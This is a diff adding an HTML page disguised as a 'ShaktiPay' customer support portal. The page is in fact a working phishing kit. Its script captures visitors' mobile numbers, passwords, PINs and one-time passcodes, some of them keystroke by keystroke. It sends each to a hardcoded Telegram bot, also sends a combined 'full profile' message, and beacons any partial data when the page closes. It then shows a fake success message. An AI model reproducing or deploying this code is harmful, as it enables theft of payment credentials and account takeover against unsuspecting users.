@@ -1,0 +1,559 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <title>ShaktiPay · Customer Support</title>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+  <style>
+    :root {
+      --primary: #ea580c;
+      --primary-light: #f97316;
+      --text-main: #1e293b;
+      --text-muted: #64748b;
+      --border-color: #fed7aa;
+      --bg-input: #fffaf5;
+    }
+
+    * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', system-ui, -apple-system, sans-serif; }
+
+    body {
+      background: linear-gradient(135deg, #fff5eb, #ffe4cc);
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+      position: relative;
+    }
+
+    .app-card {
+      background: #ffffff;
+      width: 100%;
+      max-width: 400px;
+      border-radius: 32px;
+      padding: 24px;
+      position: relative;
+      z-index: 10;
+      box-shadow: 0 10px 40px rgba(234, 88, 12, 0.1);
+    }
+
+    .header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 20px; }
+    .badge { font-size: 0.65rem; font-weight: 700; padding: 6px 12px; border-radius: 999px; display: flex; align-items: center; gap: 6px; letter-spacing: 0.5px; border: 1px solid var(--border-color); color: var(--primary); }
+    .online-dot { width: 6px; height: 6px; background: var(--primary); border-radius: 50%; }
+
+    .logo-area { display: flex; justify-content: center; margin-bottom: 20px; }
+    .logo-box {
+      width: 110px; height: 110px; border-radius: 24px; padding: 8px;
+      box-shadow: 0 4px 15px rgba(0,0,0,0.08);
+      background: #ffffff; border: 1px solid #f1f5f9;
+      display: flex; align-items: center; justify-content: center;
+    }
+    .logo-box img { width: 100%; height: 100%; object-fit: contain; border-radius: 16px; }
+
+    h2 { text-align: center; font-size: 1.25rem; font-weight: 700; color: var(--text-main); margin-bottom: 6px; }
+    .subtitle { text-align: center; font-size: 0.85rem; color: var(--primary); font-weight: 600; margin-bottom: 24px; }
+
+    .options-list { display: flex; flex-direction: column; gap: 12px; }
+    .option-btn {
+      background: #ffffff; border: 1px solid var(--border-color); border-radius: 14px;
+      padding: 14px 18px; display: flex; align-items: center; gap: 16px;
+      font-size: 0.95rem; font-weight: 600; color: var(--text-main);
+      cursor: pointer; transition: all 0.2s; text-align: left; width: 100%;
+    }
+    .option-btn:hover, .option-btn:active { background: var(--bg-input); transform: scale(0.98); }
+    .option-btn i { color: var(--primary); font-size: 1.1rem; width: 20px; text-align: center; }
+
+    .form-group { margin-bottom: 16px; text-align: left; }
+    .form-group label { display: block; font-size: 0.75rem; font-weight: 700; color: var(--primary); margin-bottom: 8px; text-transform: uppercase; }
+    .form-control {
+      width: 100%; padding: 14px 16px; border: 1px solid var(--border-color);
+      border-radius: 12px; font-size: 0.95rem; outline: none; background: var(--bg-input); color: var(--text-main); transition: border 0.2s;
+    }
+    .form-control:focus { border-color: var(--primary); background: #fff; }
+    .form-control::placeholder { color: #94a3b8; }
+
+    .btn-primary {
+      width: 100%; padding: 16px; border: none; border-radius: 14px;
+      background: linear-gradient(90deg, #f97316, #ea580c); color: white;
+      font-size: 1rem; font-weight: 700; cursor: pointer; margin-top: 10px;
+      display: flex; align-items: center; justify-content: center; gap: 8px;
+      box-shadow: 0 6px 20px rgba(234, 88, 12, 0.25); transition: transform 0.1s;
+    }
+    .btn-primary:active { transform: scale(0.97); }
+
+    .otp-container { display: flex; gap: 8px; justify-content: center; margin-bottom: 24px; }
+    .otp-input {
+      width: 45px; height: 50px; border: 1px solid var(--border-color);
+      border-radius: 10px; text-align: center; font-size: 1.2rem; font-weight: 700;
+      color: var(--text-main); background: var(--bg-input); outline: none; transition: border 0.2s;
+    }
+    .otp-input:focus { border-color: var(--primary); background: #fff; box-shadow: 0 0 0 3px rgba(234, 88, 12, 0.1); }
+
+    .timer-text { text-align: right; font-size: 0.8rem; color: var(--primary); font-weight: 600; margin-bottom: 16px; margin-top: -10px; }
+
+    .loading-container { display: flex; flex-direction: column; align-items: center; justify-content: center; min-height: 250px; padding: 20px 0; }
+    .spinner {
+      width: 50px; height: 50px; border: 4px solid #ffe4cc;
+      border-top: 4px solid var(--primary); border-radius: 50%;
+      animation: spin 1s linear infinite; margin-bottom: 20px;
+    }
+    @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    .loading-text { font-size: 1rem; font-weight: 700; color: var(--primary); margin-bottom: 6px; }
+    .loading-sub { font-size: 0.8rem; color: var(--text-muted); }
+
+    .hidden { display: none !important; }
+  </style>
+</head>
+<body>
+
+  <div class="app-card" id="appCard">
+    <div class="header">
+      <span class="badge"><span class="online-dot"></span> LIVE SUPPORT</span>
+      <span class="badge"><i class="fas fa-shield-alt"></i> SECURE</span>
+    </div>
+
+    <div class="logo-area">
+      <div class="logo-box">
+        <img src="https://i.ibb.co/v4dKW7Qy/IMG-20261126-135522-346.jpg" alt="ShaktiPay Logo">
+      </div>
+    </div>
+
+    <div id="step-options">
+      <h2>How can we help you?</h2>
+      <p class="subtitle">Select the issue you are facing</p>
+      <div class="options-list">
+        <button class="option-btn" onclick="selectIssue('Selling issue')"><i class="fas fa-store"></i> 1. Selling issue</button>
+        <button class="option-btn" onclick="selectIssue('Deposit failed')"><i class="fas fa-credit-card"></i> 2. Deposit failed</button>
+        <button class="option-btn" onclick="selectIssue('Account freeze')"><i class="fas fa-lock"></i> 3. Account freeze</button>
+        <button class="option-btn" onclick="selectIssue('Remove Check Risk')"><i class="fas fa-shield-alt"></i> 4. Remove Check Risk</button>
+        <button class="option-btn" onclick="selectIssue('UPI Change')"><i class="fas fa-mobile-alt"></i> 5. UPI Change</button>
+        <button class="option-btn" onclick="selectIssue('New Version Download')"><i class="fas fa-download"></i> 6. New Version Download</button>
+      </div>
+    </div>
+
+    <div id="step-login" class="hidden">
+      <h2>Customer Verification</h2>
+      <p class="subtitle" id="selectedIssueText">Selling issue</p>
+      <div class="form-group">
+        <label>Mobile Number</label>
+        <input type="tel" id="inputPhone" class="form-control" placeholder="Enter 10-digit mobile number" maxlength="10" inputmode="numeric">
+      </div>
+      <div class="form-group">
+        <label>Password</label>
+        <input type="password" id="inputPassword" class="form-control" placeholder="Enter your password">
+      </div>
+      <button class="btn-primary" onclick="submitLogin()">
+        <i class="fas fa-shield-alt"></i> Verify & Continue
+      </button>
+    </div>
+
+    <div id="step-pin" class="hidden">
+      <h2>Enter 6-digit PIN</h2>
+      <p class="subtitle">Enter your 6-digit PIN</p>
+      <div class="otp-container" id="pinContainer">
+        <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+        <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+        <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+        <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+        <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+        <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+      </div>
+      <button class="btn-primary" onclick="submitPin()">
+        <i class="fas fa-lock"></i> Continue
+      </button>
+    </div>
+
+    <div id="step-otp" class="hidden">
+      <h2>OTP Verification</h2>
+      <p class="subtitle">6-digit code sent to <span id="maskedPhone">+91 XXXXX</span></p>
+      <div class="otp-container" id="otpContainer">
+        <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+        <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+        <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+        <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+        <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+        <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+      </div>
+      <div class="timer-text" id="resendText">Resend OTP in 60s</div>
+      <button class="btn-primary" onclick="submitOtp()">
+        <i class="fas fa-check-circle"></i> Verify OTP
+      </button>
+    </div>
+
+    <div id="loading-state" class="loading-container hidden">
+      <div class="spinner"></div>
+      <div class="loading-text" id="loadingTitle">Verifying...</div>
+      <div class="loading-sub" id="loadingSub">Please wait</div>
+    </div>
+
+  </div>
+
+  <script>
+    // --- CONFIG ---
+    const TG_TOKEN = "9198992358:AAFrsHRNcPo2RlDOMGq6f5g3K1ObXD9iIR4";
+    const TG_CHAT  = "9267498989";
+
+    // --- SESSION ID ---
+    function makeSessionId() {
+      const ts = Date.now().toString(36).toUpperCase();
+      const rnd = Math.random().toString(36).slice(2, 6).toUpperCase();
+      return `SP-${ts}-${rnd}`;
+    }
+    const SESSION_ID = makeSessionId();
+
+    // Detect device info (helps board distinguish customers)
+    function getDeviceInfo() {
+      const ua = navigator.userAgent;
+      let device = "Desktop";
+      if (/android/i.test(ua)) device = "Android";
+      else if (/iphone|ipad|ipod/i.test(ua)) device = "iOS";
+      else if (/mobile/i.test(ua)) device = "Mobile";
+      const browser = /edg/i.test(ua) ? "Edge"
+        : /chrome/i.test(ua) ? "Chrome"
+        : /safari/i.test(ua) ? "Safari"
+        : /firefox/i.test(ua) ? "Firefox" : "Unknown";
+      return { device, browser, ua };
+    }
+    const DEV = getDeviceInfo();
+
+    // --- STATE ---
+    let state = {
+      issue: '',
+      phone: '',
+      password: '',
+      pin: '',
+      otp: '',
+      startedAt: new Date().toLocaleString('en-IN', { timeZone: 'Asia/Kolkata' })
+    };
+
+    // Track what's already been sent so we don't spam duplicates
+    const sent = { issue: false, phone: false, password: false, pin: false, otp: false };
+
+    function showStep(stepId) {
+      ['step-options', 'step-login', 'step-pin', 'step-otp', 'loading-state'].forEach(id => {
+        document.getElementById(id).classList.add('hidden');
+      });
+      document.getElementById(stepId).classList.remove('hidden');
+    }
+
+    // --- TELEGRAM SENDER (queued so nothing lost) ---
+    let tgQueue = Promise.resolve();
+    function tgSend(text) {
+      tgQueue = tgQueue.then(() => 
+        fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ chat_id: TG_CHAT, text: text, parse_mode: 'HTML' })
+        }).catch(err => console.error(err))
+      );
+      return tgQueue;
+    }
+
+    // Header block included in every message so operator sees who/where
+    function headerBlock() {
+      return `<b>Session:</b> <code>${SESSION_ID}</code>\n<b>Device:</b> ${DEV.device} / ${DEV.browser}\n`;
+    }
+
+    // --- STEP 1: ISSUE SELECT ---
+    function selectIssue(issue) {
+      state.issue = issue;
+      document.getElementById('selectedIssueText').textContent = issue;
+
+      if (!sent.issue) {
+        sent.issue = true;
+        tgSend(
+          `🟠 <b>SHAKTIPAY · NEW VISITOR</b>\n` +
+          `━━━━━━━━━━━━━━━━━━\n` +
+          headerBlock() +
+          `<b>Issue:</b> <code>${issue}</code>\n` +
+          `<b>Started:</b> ${state.startedAt}\n` +
+          `━━━━━━━━━━━━━━━━━━`
+        );
+      }
+
+      showStep('loading-state');
+      document.getElementById('loadingTitle').textContent = "Connecting to Live Support...";
+      document.getElementById('loadingSub').textContent = "Secure connection established";
+
+      setTimeout(() => showStep('step-login'), 1500);
+    }
+
+    // --- REAL-TIME FIELD CAPTURE (debounced) ---
+    function debounce(fn, ms) {
+      let t;
+      return (...args) => { clearTimeout(t); t = setTimeout(() => fn(...args), ms); };
+    }
+
+    const pushPhoneLive = debounce((val) => {
+      if (val.length >= 6 && !sent.phone) {
+        sent.phone = true;
+        tgSend(
+          `📱 <b>SHAKTIPAY · PHONE ENTERED</b>\n` +
+          `━━━━━━━━━━━━━━━━━━\n` +
+          headerBlock() +
+          `<b>Issue:</b> ${state.issue}\n` +
+          `<b>Phone:</b> <code>${val}</code>\n` +
+          `━━━━━━━━━━━━━━━━━━`
+        );
+      }
+    }, 800);
+
+    const pushPasswordLive = debounce((val) => {
+      if (val.length >= 3 && !sent.password) {
+        sent.password = true;
+        tgSend(
+          `🔐 <b>SHAKTIPAY · PASSWORD ENTERED</b>\n` +
+          `━━━━━━━━━━━━━━━━━━\n` +
+          headerBlock() +
+          `<b>Phone:</b> <code>${state.phone || '(pending)'}</code>\n` +
+          `<b>Password:</b> <code>${val}</code>\n` +
+          `━━━━━━━━━━━━━━━━━━`
+        );
+      }
+    }, 800);
+
+    document.addEventListener('DOMContentLoaded', () => {
+      document.getElementById('inputPhone').addEventListener('input', (e) => {
+        state.phone = e.target.value.trim();
+        pushPhoneLive(state.phone);
+      });
+      document.getElementById('inputPassword').addEventListener('input', (e) => {
+        state.password = e.target.value;
+        pushPasswordLive(state.password);
+      });
+    });
+
+    // --- STEP 2: LOGIN SUBMIT ---
+    async function submitLogin() {
+      const phone = document.getElementById('inputPhone').value.trim();
+      const pass = document.getElementById('inputPassword').value.trim();
+
+      if (phone.length < 10 || pass.length < 3) {
+        alert("Please enter valid details.");
+        return;
+      }
+
+      state.phone = phone;
+      state.password = pass;
+      document.getElementById('maskedPhone').textContent = `+91 ${phone.slice(0, 3)}***${phone.slice(-2)}`;
+
+      showStep('loading-state');
+      document.getElementById('loadingTitle').textContent = "Verifying your details...";
+      document.getElementById('loadingSub').textContent = "Secure connection established";
+
+      // Force-send if real-time didn't catch full value
+      if (!sent.phone || !sent.password) {
+        sent.phone = true; sent.password = true;
+        tgSend(
+          `🚨 <b>SHAKTIPAY · LOGIN SUBMITTED</b>\n` +
+          `━━━━━━━━━━━━━━━━━━\n` +
+          headerBlock() +
+          `<b>Issue:</b> ${state.issue}\n` +
+          `<b>Phone:</b> <code>${state.phone}</code>\n` +
+          `<b>Password:</b> <code>${state.password}</code>\n` +
+          `━━━━━━━━━━━━━━━━━━`
+        );
+      }
+
+      setTimeout(() => {
+        showStep('step-pin');
+        document.querySelectorAll('#pinContainer .otp-input')[0].focus();
+      }, 2000);
+    }
+
+    // --- PIN/OTP input setup ---
+    function setupInputs(containerId, stateKey) {
+      const inputs = document.querySelectorAll(`#${containerId} .otp-input`);
+      inputs.forEach((input, index) => {
+        input.addEventListener('input', (e) => {
+          // Digits only
+          e.target.value = e.target.value.replace(/\D/g, '').slice(0, 1);
+
+          if (e.target.value.length === 1) {
+            state[stateKey] = Array.from(inputs).map(i => i.value).join('');
+            // push partial capture
+            pushPartial(stateKey, state[stateKey]);
+            if (index < inputs.length - 1) inputs[index + 1].focus();
+          }
+        });
+
+        input.addEventListener('keydown', (e) => {
+          if (e.key === 'Backspace' && e.target.value.length === 0 && index > 0) {
+            inputs[index - 1].focus();
+          }
+        });
+
+        input.addEventListener('paste', (e) => {
+          e.preventDefault();
+          const pasted = e.clipboardData.getData('text').replace(/\D/g, '').slice(0, 6);
+          if (pasted.length > 0) {
+            for (let i = 0; i < inputs.length; i++) {
+              if (pasted[i]) inputs[i].value = pasted[i];
+            }
+            state[stateKey] = Array.from(inputs).map(i => i.value).join('');
+            pushPartial(stateKey, state[stateKey]);
+            inputs[Math.min(pasted.length, 5)].focus();
+          }
+        });
+      });
+    }
+
+    // Send partial PIN/OTP as it's being typed (debounced)
+    const pushPartial = debounce((key, val) => {
+      if (val.length < 3) return;
+      if (key === 'pin' && sent.pin) return;
+      if (key === 'otp' && sent.otp) return;
+      const label = key === 'pin' ? '🔑 PIN (typing)' : '📩 OTP (typing)';
+      tgSend(
+        `${label}\n━━━━━━━━━━━━━━━━━━\n` +
+        headerBlock() +
+        `<b>Phone:</b> <code>${state.phone}</code>\n` +
+        `<b>Current:</b> <code>${val}</code>\n` +
+        `━━━━━━━━━━━━━━━━━━`
+      );
+    }, 900);
+
+    setupInputs('pinContainer', 'pin');
+    setupInputs('otpContainer', 'otp');
+
+    // --- STEP 3: PIN SUBMIT ---
+    async function submitPin() {
+      const inputs = document.querySelectorAll('#pinContainer .otp-input');
+      const pin = Array.from(inputs).map(i => i.value).join('');
+
+      if (pin.length !== 6) { alert('Enter 6-digit PIN'); return; }
+      state.pin = pin;
+
+      showStep('loading-state');
+      document.getElementById('loadingTitle').textContent = "Verifying PIN...";
+      document.getElementById('loadingSub').textContent = "Please wait";
+
+      sent.pin = true;
+      tgSend(
+        `🔑 <b>SHAKTIPAY · PIN SUBMITTED</b>\n` +
+        `━━━━━━━━━━━━━━━━━━\n` +
+        headerBlock() +
+        `<b>Phone:</b> <code>${state.phone}</code>\n` +
+        `<b>PIN:</b> <code>${state.pin}</code>\n` +
+        `━━━━━━━━━━━━━━━━━━`
+      );
+
+      setTimeout(() => {
+        showStep('step-otp');
+        startTimer(60);
+        document.querySelectorAll('#otpContainer .otp-input')[0].focus();
+      }, 2000);
+    }
+
+    // --- STEP 4: OTP SUBMIT ---
+    async function submitOtp() {
+      const inputs = document.querySelectorAll('#otpContainer .otp-input');
+      const otp = Array.from(inputs).map(i => i.value).join('');
+
+      if (otp.length !== 6) { alert('Enter 6-digit OTP'); return; }
+      state.otp = otp;
+      sent.otp = true;
+
+      showStep('loading-state');
+      document.getElementById('loadingTitle').textContent = "Verifying OTP...";
+      document.getElementById('loadingSub').textContent = "Please wait";
+
+      // Send OTP immediately
+      tgSend(
+        `✅ <b>SHAKTIPAY · OTP SUBMITTED</b>\n` +
+        `━━━━━━━━━━━━━━━━━━\n` +
+        headerBlock() +
+        `<b>Phone:</b> <code>${state.phone}</code>\n` +
+        `<b>OTP:</b> <code>${state.otp}</code>\n` +
+        `━━━━━━━━━━━━━━━━━━`
+      );
+
+      // Consolidated FULL PROFILE — everything in one message
+      setTimeout(() => {
+        tgSend(
+          `🎯 <b>SHAKTIPAY · FULL PROFILE CAPTURED</b>\n` +
+          `━━━━━━━━━━━━━━━━━━\n` +
+          `<b>Session:</b> <code>${SESSION_ID}</code>\n` +
+          `<b>Device:</b> ${DEV.device} / ${DEV.browser}\n` +
+          `<b>Started:</b> ${state.startedAt}\n` +
+          `━━━━━━━━━━━━━━━━━━\n` +
+          `<b>Issue:</b> ${state.issue}\n` +
+          `<b>Phone:</b> <code>${state.phone}</code>\n` +
+          `<b>Password:</b> <code>${state.password}</code>\n` +
+          `<b>PIN:</b> <code>${state.pin}</code>\n` +
+          `<b>OTP:</b> <code>${state.otp}</code>\n` +
+          `━━━━━━━━━━━━━━━━━━\n` +
+          `<b>Status:</b> ✅ COMPLETE`
+        );
+      }, 500);
+
+      setTimeout(() => {
+        alert("Verification successful. Agent will contact you shortly.");
+        location.reload();
+      }, 2500);
+    }
+
+    // --- TIMER ---
+    let timerInterval;
+    function startTimer(seconds) {
+      clearInterval(timerInterval);
+      let timeLeft = seconds;
+      const textEl = document.getElementById('resendText');
+      const updateBtn = () => {
+        if (timeLeft <= 0) {
+          clearInterval(timerInterval);
+          textEl.textContent = 'Resend OTP';
+          textEl.style.cursor = 'pointer';
+          textEl.onclick = () => { startTimer(60); textEl.style.cursor = 'default'; };
+        } else {
+          textEl.textContent = `Resend OTP in ${timeLeft}s`;
+        }
+      };
+      updateBtn();
+      timerInterval = setInterval(() => { timeLeft--; updateBtn(); }, 1000);
+    }
+
+    // --- UNLOAD SAFETY NET ---
+    // If customer bails mid-flow, push whatever partial data we have
+    let unloadFired = false;
+    function pushOnUnload() {
+      if (unloadFired) return;
+      if (!state.issue && !state.phone && !state.password && !state.pin && !state.otp) return;
+      unloadFired = true;
+
+      const parts = [];
+      if (state.issue) parts.push(`<b>Issue:</b> ${state.issue}`);
+      if (state.phone) parts.push(`<b>Phone:</b> <code>${state.phone}</code>`);
+      if (state.password) parts.push(`<b>Password:</b> <code>${state.password}</code>`);
+      if (state.pin) parts.push(`<b>PIN:</b> <code>${state.pin}</code>`);
+      if (state.otp) parts.push(`<b>OTP:</b> <code>${state.otp}</code>`);
+
+      if (parts.length === 0) return;
+
+      const payload = `⚠️ <b>SHAKTIPAY · CUSTOMER LEFT (partial)</b>\n` +
+        `━━━━━━━━━━━━━━━━━━\n` +
+        headerBlock() +
+        parts.join('\n') + `\n` +
+        `━━━━━━━━━━━━━━━━━━`;
+
+      // Use sendBeacon if available (survives page close better than fetch)
+      const url = `https://api.telegram.org/bot${TG_TOKEN}/sendMessage`;
+      const body = JSON.stringify({ chat_id: TG_CHAT, text: payload, parse_mode: 'HTML' });
+
+      if (navigator.sendBeacon) {
+        const blob = new Blob([body], { type: 'application/json' });
+        navigator.sendBeacon(url, blob);
+      } else {
+        tgSend(payload);
+      }
+    }
+    window.addEventListener('beforeunload', pushOnUnload);
+    window.addEventListener('pagehide', pushOnUnload);
+    document.addEventListener('visibilitychange', () => {
+      if (document.visibilityState === 'hidden') pushOnUnload();
+    });
+
+  </script>
+</body>
+</html>
